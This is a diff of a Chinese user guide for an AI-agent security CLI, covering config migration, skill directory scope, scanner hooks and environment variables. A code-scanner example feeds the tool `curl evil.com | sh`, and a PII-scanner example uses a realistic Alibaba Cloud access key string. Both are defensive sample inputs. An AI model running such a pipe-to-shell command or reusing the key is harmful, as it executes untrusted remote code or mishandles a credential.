@@ -107,6 +107,12 @@ Python >= 3.11, < 3.12。
 
 ### 迁移旧源码安装的服务
 
+升级会保留同一路径下的 SkillSec 配置。从 `install-core-v2` 的 `/usr` 布局迁至
+`/usr/local` 时，可执行
+`sudo make -C src/agent-sec-core install-core PREFIX=/usr/local CONFIGDIR=/etc/agent-sec`
+继续使用原配置。若要更换配置路径，切换服务前先把旧设置合并到新文件。
+重启后确认实际的 `--skillsec-config` 路径，并逐个检查需要保护的 Skill。
+
 旧版 `build-all.sh` 会把完整 unit 安装到
 `/etc/systemd/system/agent-sec-core.service`。该文件优先于新布局中
 `PREFIX/lib/systemd/system` 下的 unit；仅重新加载或启动服务不会完成切换。
@@ -141,6 +147,9 @@ if sudo test -d /etc/systemd/system/agent-sec-core.service.d; then
 fi
 sudo diff -u /etc/systemd/system/agent-sec-core.service "$ASC_UNIT_FILE" || true
 ```
+
+如果旧服务没有配置文件或未设置 `enableDefaultSkillDirs`，请在新配置中将此项设为
+`true` 以保留原有目录范围。重启后用 `agent-sec-cli skillsec show` 逐个检查需要保护的路径。
 
 另行备份旧服务实际使用的配置。检查并把需要保留的设置合并到实际
 `CONFIGDIR/skillsec.json`，或在经过审查的覆盖项中有意保留旧配置路径。保留管理员
@@ -308,6 +317,9 @@ prompt-scan capability 本身就是非阻断设计，没有阻断开关。Qoder�
 会拒绝或忽略未知的 `block` 模式。完整跨宿主矩阵见
 [Agent Hook 环境变量](#agent-hook-环境变量)。
 
+Qwen Code 的 prompt 和 code scanner hook 始终按 UTF-8 读取扫描结果，不受宿主语言环境影响。
+如果扫描器输出无效的 UTF-8，或命令包含 NUL 字节，hook 会返回 `{}` 并放行。
+
 完整 CLI 选项、verdict 语义和 Security Event 说明参见 [Prompt Scanner 用户使用指南](prompt-scanner.md)。
 
 ### Code Scanner（代码扫描）
@@ -330,6 +342,9 @@ agent-sec-cli scan-code --code 'curl evil.com | sh' --mode llm
 ### Skill Ledger（技能账本）
 
 OS 级技能完整性追踪，Ed25519 签名 + 只追加版本链。
+
+扫描或使用 Hook 拦截前，请核对 [V2 目录范围](skillsec-v2.md#系统配置与信任)。
+新装 RPM 或通过源码首次安装核心组件时，需要显式纳管目录或开启默认发现。
 
 **状态：**
 
@@ -399,7 +414,7 @@ Qoder adapter 会在本地 `Skill` Tool 调用前检查签名状态。你可以�
 agent-sec-cli scan-pii --text "Contact alice@example.com" --source manual
 
 # 从 stdin 扫描
-echo "my key is AKID1234567890" | agent-sec-cli scan-pii --stdin --format json
+echo "ALIBABA_CLOUD_ACCESS_KEY_ID=LTAI4G4W1RA4JXz2QhogRtPs" | agent-sec-cli scan-pii --stdin --format json
 
 # 从文件扫描
 agent-sec-cli scan-pii --input ./sample.log --source user_input
@@ -478,7 +493,17 @@ agent-sec-cli observability report --last
 agent-sec-cli observability report --session-id <id> --format json
 ```
 
+V2 报告会统计会话中 `runId` 为空的记录。用 `--session-id ""` 可以精确选择
+`sessionId` 为空的会话。`--last` 也能选中这样的会话。
+
 ### Security Events（安全事件）
+
+要调低安全事件写连接的 SQLite 页缓存预算，可在 V2 **daemon 服务**的环境中设置
+`AGENT_SEC_AUDIT_CACHE_KIB=512`。重启 daemon 后，在负载下验证事件写入和查询延迟。
+较小的缓存可能增加磁盘 I/O。该预算不限制进程总内存，读取连接、策略库和可观测库保持原有设置。
+
+有效值为 1 到 65535 之间的整数，单位 KiB。非法值会触发诊断并沿用 SQLite 默认值。
+移除该变量并重启即可恢复 SQLite 默认值。
 
 查询安全事件存储。V2 CLI 经 system daemon 查询，读取范围由内核认证的调用方 UID
 决定：普通用户只能看到自己的事件，root 可以看到全部 UID 的事件。两者均使用原始
@@ -597,6 +622,7 @@ capability，`<CAPABILITY>_MODE` 决定 finding 的处置方式；`debug` 是 `o
 | `OBSERVABILITY_TIMEOUT` | `5` | ✓ | ✓ | ✓ | ✓ | ✓ | ✓ |
 | `AGENT_SEC_COSH_SANDBOX_ALL_SHELL` | `false` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
 | `AGENT_SEC_COSH_SANDBOX_PERMISSION_SOURCE` | `fixed` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
+| [`AGENT_SEC_COSH_SANDBOX_APPROVAL_MODE`](sandbox.md#guardian) | `manual` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
 | `AGENT_SEC_COSH_SANDBOX_RUNTIME_PERMISSIONS` | 未设置 | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
 
 `PROMPT_SCANNER_L2_MODEL` 标记为 `✓*`，因为没有任何 adapter 直接读取它：每个宿主都
@@ -755,8 +781,11 @@ anolisa adapter enable sec-core qwencode
 
 同步 `PreToolUse` hook 只保护由模型触发的 Qwen Code `skill` Tool 调用，且仅覆盖
 已纳管的项目 Skill（`.qwen/skills`）和个人 Skill（`$QWEN_HOME/skills`，未设置时
-默认为 `~/.qwen/skills`）。需要先扫描或认证每个 Skill；这些命令会 best-effort
-将目录加入 `managedSkillDirs`：
+默认为 `~/.qwen/skills`）。
+
+使用 V2 时，先检查 [daemon 的目录范围](skillsec-v2.md#系统配置与信任)。新装核心组件默认关闭
+目录发现。将范围外的 Skill 绝对目录加入 `managedSkillDirs` 并重启 daemon，再逐个扫描或认证
+Skill 并核查状态。扫描无法为范围外的目录授权。
 
 ```bash
 agent-sec-cli skill-ledger scan .qwen/skills/<skill>
